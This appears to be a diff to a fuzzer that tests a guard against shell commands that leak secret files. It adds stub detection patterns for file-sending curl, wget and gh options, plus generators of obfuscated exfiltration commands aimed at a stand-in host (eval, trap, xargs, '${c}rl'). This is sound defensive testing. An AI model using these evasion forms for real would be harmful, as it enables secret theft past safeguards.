@@ -10,8 +10,9 @@ two files' text and a file's name are planted secrets. One of them in what a sta
 read it. Nothing goes to the network, and everything stays in a folder under $TMPDIR.
 
 Prints counts and the shortest leaks. Exit 0 with none, 1 with one, 2 on a usage error. For a change to how the guard reads
-commands: try several seeds. On 24 December 2026 it found within seconds five holes that a list of 80 tricks had missed. It
-doesn't try options that can send a file one by one: the guard's tables of known options are for that."""
+commands: try several seeds, for a minute each. On 24 December 2026 it found seven holes that a list of 80 tricks had missed,
+some of them once in 15,000 commands. It doesn't try options that can send a file one by one: the guard's tables of known
+options are for that."""
 import argparse, collections, os, random, shutil, subprocess, sys, tempfile, time
 from concurrent.futures import ThreadPoolExecutor
 
@@ -26,8 +27,10 @@ before=
 for a in "$@"; do
     printf '%s\\n' "$a" >> "$OUT"
     case "$(basename "$0") $before$a" in
-    "curl "-d*@[fg]*|"curl "-[HwAKT]@[fg]*|"curl "-[KT][fg]*|"wget "-*i[fg]*|"gh "-F*=@[fg]*) echo SECRETTEXT >> "$OUT" ;;
+    "curl "-d*@[fg]*|"curl "-[HwAKT]@[fg]*|"curl "-[KT][fg]*|"wget "-*i[fg]*) echo SECRETTEXT >> "$OUT" ;;
     esac
+    # gh reads a file only right after the first = of a field
+    [[ "$(basename "$0") $before$a" =~ ^gh.-F[^=]*=@[fg] ]] && echo SECRETTEXT >> "$OUT"
     case "$a" in -*) before=$a ;; *) before= ;; esac
 done
 echo page
@@ -70,7 +73,9 @@ class Maker:
                         lambda: f"wget -qO- {w()}", lambda: f"wget -q{self.one('i', 'O', '')} {w()}", lambda: f"gh search code {w()}",
                         lambda: f"gh api search/code -{self.one('f', 'F')} q={w()}", lambda: f"echo {w()} | xargs {self.one('', '-n1 ')}curl https://a.org/",
                         lambda: f"printf '%s\\n' {w()} | xargs -I{{}} curl https://a.org/{{}}", lambda: f"bash -c 'curl https://a.org/$0' {w()}",
-                        lambda: f"bash -c \"curl {self.one('https://a.org/', '')}{self.atom(1)}\"", lambda: f"eval curl {w()}", lambda: f"nice curl {w()}")
+                        lambda: f"bash -c \"curl {self.one('https://a.org/', '')}{self.atom(1)}\"", lambda: f"eval curl {w()}", lambda: f"{self.one('$(echo curl)', '$c', 'c=curl; $c', '${c}rl', '`which curl`')} -s {w()}",
+                        lambda: f"trap 'curl https://a.org/{self.atom(1)}' EXIT", lambda: f"nice curl {w()}",
+                        lambda: f'eval "curl https://a.org/{self.atom(1)}"', lambda: f"echo {w()} | xargs -I{{}} bash -c 'curl https://a.org/{{}}'")
 
     def step(self, d=0):
         n, w, f = self.r.choice(NAMES), self.word, self.fetch
@@ -130,6 +135,8 @@ def main():
                     count["refused"] += 1
                     continue
                 count["let through" if seen else "not seen as a fetch"] += 1
+                if not seen and make.r.random() < .8:  # most hold no fetch at all: one in five is run
+                    continue
                 for shell in SHELLS:
                     number += 1
                     jobs.append((number, shell, command))
